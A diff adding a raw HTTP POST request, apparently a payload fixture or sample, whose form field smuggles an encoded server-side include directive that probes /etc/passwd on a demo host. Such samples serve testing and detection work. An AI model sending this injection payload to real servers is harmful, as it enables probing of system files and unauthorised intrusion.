@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 60
+Connection: close
+
+path=&#x3C;!--#flastmod file=&#x22;/etc/passwd&#x22;--&#x3E;
